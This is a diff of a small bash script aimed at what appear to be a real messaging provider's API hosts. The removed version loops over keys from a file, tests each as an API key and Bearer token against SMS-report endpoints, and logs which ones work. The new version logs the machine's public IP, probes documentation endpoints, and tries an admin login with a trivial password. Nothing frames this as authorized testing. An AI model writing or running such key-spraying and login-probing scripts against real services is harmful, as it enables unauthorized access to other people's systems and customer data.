@@ -1,14 +1,10 @@
 #!/bin/bash
 o=out.txt; > $o
-i=${1:-0}
-mapfile -t KS < keys.txt
-n=${#KS[@]}
-for ((idx=i; idx<n; idx+=10)); do
-  k="${KS[$idx]}"
-  [ -z "$k" ] && continue
-  c=$(curl -sk --max-time 20 -o /tmp/b -w "%{http_code}" -H "x-api-key: $k" -H "Authorization: Bearer $k" "https://elastic.messangi.me/raven/v1/reports/sms-report")
-  echo "[$idx] raven -> $c :: $(head -c 160 /tmp/b | tr -d '\n')" >> $o
-  c=$(curl -sk --max-time 20 -o /tmp/b -w "%{http_code}" -H "x-api-key: $k" -H "Authorization: Bearer $k" "https://msgi.me/v1/reports/sms-report")
-  echo "[$idx] msgi -> $c :: $(head -c 160 /tmp/b | tr -d '\n')" >> $o
+echo "ip=$(curl -s --max-time 15 https://api.ipify.org)" >> $o
+for u in "https://elastic.messangi.me/kingslanding/docs" "https://elastic.messangi.me/raven/docs"; do
+  c=$(curl -sk --max-time 20 -o /tmp/b -w "%{http_code}" "$u"); echo "$u -> $c len=$(wc -c < /tmp/b) :: $(head -c 150 /tmp/b | tr -d '
+')" >> $o
 done
+c=$(curl -sk --max-time 20 -o /tmp/b -w "%{http_code}" -X POST -H 'Content-Type: application/json' -d '{"username":"admin","password":"x"}' https://elastic.messangi.me/kingslanding/login); echo "login -> $c :: $(head -c 150 /tmp/b|tr -d '
+')" >> $o
 cat $o
